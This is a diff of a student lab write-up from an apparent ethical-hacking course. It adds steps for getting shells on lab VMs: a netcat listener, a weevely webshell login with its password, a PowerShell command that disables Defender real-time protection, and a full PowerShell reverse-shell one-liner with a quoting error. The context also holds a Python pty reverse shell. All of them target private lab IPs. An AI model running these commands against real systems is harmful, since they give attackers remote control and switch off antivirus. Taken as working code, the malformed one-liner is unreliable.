@@ -24,9 +24,20 @@ After this connection had been made we were able to run a wireshark capture to s
 
 ![image](https://github.com/Berrym-tech/Ethical-Hacking-SEC-335/assets/71224774/12839b00-92b8-4a94-bc4e-c9272465faed)
 
-After this we moved onto pippin and leveraging an uploaded webshell to connect in a similar way.
+After this we moved onto pippin and leveraging an uploaded webshell to connect in a similar way. Once we know the webshell is on the target, we can run the command to get into the targets computer. We first start the connection with our computer using the first command shown below, then we connect using the second command:
 
+* nc -nlvp 4449
+* weevely http://10.0.5.25/upload/maxwell-weevely2.php B@seb@ll2o2o!
 
+After this is done we go and move to our Windows 10 VM and try to make a connection between this and our Kali VM. Before we run anything we have to disable AV protection on the computer. We do this by running the command:
+
+* Set-MpPreference -DisableRealtimeMonitoring $true
+
+After this command has been run we run the next command to connect to our listening Kali VM.
+
+* powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.78,4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+
+Once this command has run, you go back to your Kali VM and there should be a stable connection made between the 2 VM's.
 
 python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.78',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
 # Reflection
